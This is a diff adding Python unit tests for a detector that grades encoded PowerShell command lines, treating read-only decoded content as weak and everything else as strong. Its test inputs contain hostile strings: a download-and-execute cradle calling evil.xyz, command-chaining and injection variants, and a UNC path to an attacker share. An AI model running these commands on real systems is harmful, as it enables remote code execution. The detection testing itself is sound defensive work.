@@ -5,6 +5,7 @@ Câu lệnh viết theo kiểu log thật (đường dẫn đầy đủ, ngoặc
 Không gọi Ollama. Chạy: .venv\\Scripts\\python.exe -m unittest discover -s tests
 """
 import sys
+import base64
 import unittest
 from pathlib import Path
 
@@ -113,6 +114,38 @@ class AttackToolSignatureTests(unittest.TestCase):
         }
         hits = {name: strong(e) for name, e in benign.items() if strong(e)}
         self.assertEqual({}, hits)
+
+
+class EncodedCommandTests(unittest.TestCase):
+    """-EncodedCommand chỉ hạ xuống tín hiệu yếu khi giải mã trọn vẹn và chỉ gồm lệnh đọc (Demo 10)."""
+    WEAK = "Encoded PowerShell, Read-Only Content (MITRE T1027.010)"
+
+    @staticmethod
+    def b64(text):
+        return base64.b64encode(text.encode("utf-16-le")).decode()
+
+    def findings(self, cmd):
+        return correlate_security_events([proc(cmd)])
+
+    def test_read_only_content_is_weak(self):
+        for text in ("Get-Service | Select-Object -First 3", "Get-Process", "Get-Date; Get-HotFix"):
+            for prefix in ("powershell.exe -NoProfile -EncodedCommand ",
+                           r'"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoP -W Hidden -enc '):
+                f = self.findings(prefix + self.b64(text))
+                self.assertEqual(([self.WEAK], []), (f["stages"], f["strong_stages"]), (prefix, text))
+
+    def test_everything_else_stays_strong(self):
+        ok = self.b64("Get-Service")
+        bad = [f"powershell.exe -nop -enc {self.b64(t)}" for t in (
+            "IEX (New-Object Net.WebClient).DownloadString('http://evil.xyz/a')",
+            "Get-Service; Start-Process calc", "Get-Service | ForEach-Object { iex $_ }",
+            "Get-Process $(iex evil)", "Get-Service & calc.exe", "Get-ChildItem \\\\evil\\share", "Get-Service\ncalc")]
+        bad += [f"powershell.exe -nop -enc {ok[:-3]}", f"powershell.exe -nop -enc {ok} & calc.exe",
+                f"powershell.exe -nop -File evil.ps1 -enc {ok}", f"cmd.exe /c powershell.exe -nop -enc {ok}",
+                "powershell.exe -w hidden -nop -enc SQBFAFgAIAA...",
+                f"C:\\Temp\\notpowershell.exe -nop -enc {ok}",
+                f"C:\\Temp\\powershell.exe -nop -enc {ok}"]
+        self.assertEqual([], [c for c in bad if not self.findings(c)["strong_stages"]])
 
 
 class BenignCorpusTests(unittest.TestCase):
